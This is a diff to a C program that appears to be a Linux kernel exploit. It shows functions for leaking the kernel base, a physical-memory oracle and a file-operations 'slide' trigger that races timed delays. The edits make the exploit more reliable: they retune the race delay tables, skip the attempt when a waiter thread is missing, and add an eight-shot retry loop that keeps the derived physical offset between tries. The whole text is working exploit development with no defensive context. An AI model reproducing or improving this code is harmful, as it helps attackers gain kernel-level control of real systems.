@@ -946,7 +946,7 @@ void slide_pselect_stack_copy(void) {
   }
 
   int pipefd[2] = {-1, -1};
-  SYSCHK(pipe(pipefd));
+  SYSCHK(pipe2(pipefd, O_CLOEXEC));
   int block_fd = (int)syscall(SYS_timerfd_create, CLOCK_MONOTONIC, 0);
   if (block_fd < 0) {
     pr_warning("slide timerfd_create failed errno=%d; using pipe read end\n",
@@ -1601,6 +1601,16 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
     int tid = atomic_load(&slide_waiter_tid);
 #endif
 
+    if (tid <= 0) {
+      pr_info("slide sched skip tid=%d calls=%d seq=%d; waiter not published\n",
+              tid, atomic_load(&slide_consume_calls), seq);
+      atomic_store(&slide_consume_stop, 1);
+      while (atomic_load(&slide_consume_go)) {
+        __asm__ volatile("yield" ::: "memory");
+      }
+      return NULL;
+    }
+
     if (seq == 1) {
       slide_apply_route_fine_delay();
     }
@@ -2046,7 +2056,7 @@ static int slide_restore_physical_oracle(void) {
 static int app_trigger_fops_slide_slot(size_t slot) {
   static size_t delay_index;
   static const int delays[] = {
-    70000, 60000, 80000, 40000, 90000, 50000,
+    20000, 60000, 80000, 40000, 90000, 70000,
     30000, 20000, 75000, 65000, 85000, 55000,
   };
   if (!select_slide_payload_index(slot)) {
@@ -2112,7 +2122,7 @@ int app_trigger_fops_oracle_slot(size_t slot) {
 int app_trigger_fops_slide_route(void) {
   static size_t delay_index;
   static const int delays[] = {
-    70000, 60000, 80000, 40000, 90000, 50000,
+    20000, 60000, 80000, 40000, 90000, 70000,
     30000, 20000, 75000, 65000, 85000, 55000,
   };
 #if defined(APP_CLOSED_FOPS_ROUTE) && APP_CLOSED_FOPS_ROUTE
@@ -2159,7 +2169,31 @@ int app_trigger_fops_slide_route(void) {
           (unsigned int)slide_enter_delay_usec(),
           (unsigned long long)slide_route_fine_delay_ticks);
   app_publish_writer_started();
-  return slide_trigger_physical_state();
+
+  /* 8-shot fops retry with the retained p0 offset: parent, target, lock
+   * and the underlying physical offset are NOT re-derived between
+   * attempts, only the coarse delay advances. A single missed window no
+   * longer costs the whole supervisor attempt. */
+  for (int fops_retry = 1; fops_retry <= 8; fops_retry++) {
+    if (slide_trigger_physical_state()) {
+      pr_info("app fops slide succeeded retry=%d/8\n", fops_retry);
+      return 1;
+    }
+    pr_warning("app fops slide retry=%d/8 failed\n", fops_retry);
+    if (fops_retry < 8) {
+      int next_delay =
+          delays[delay_index % (sizeof(delays) / sizeof(delays[0]))];
+      delay_index++;
+      snprintf(delay_arg, sizeof(delay_arg), "%d", next_delay);
+      SYSCHK(setenv("SLIDE_ENTER_DELAY_USEC", delay_arg, 1));
+      slide_route_fine_delay_ticks = slide_select_route_fine_delay_ticks();
+      if (slide_route_fine_delay_ticks == UINT64_MAX) {
+        return 0;
+      }
+      usleep(10000);
+    }
+  }
+  return 0;
 }
 #endif
 
@@ -2797,7 +2831,7 @@ int slide_leak_kernel_base(void) {
 #endif
 
     int raw_fds[2];
-    SYSCHK(pipe(raw_fds));
+    SYSCHK(pipe2(raw_fds, O_CLOEXEC));
     int fds[2];
     fds[0] = SYSCHK(fcntl(raw_fds[0], F_DUPFD, SLIDE_PSELECT_NFDS + 128));
     fds[1] = SYSCHK(fcntl(raw_fds[1], F_DUPFD, SLIDE_PSELECT_NFDS + 129));
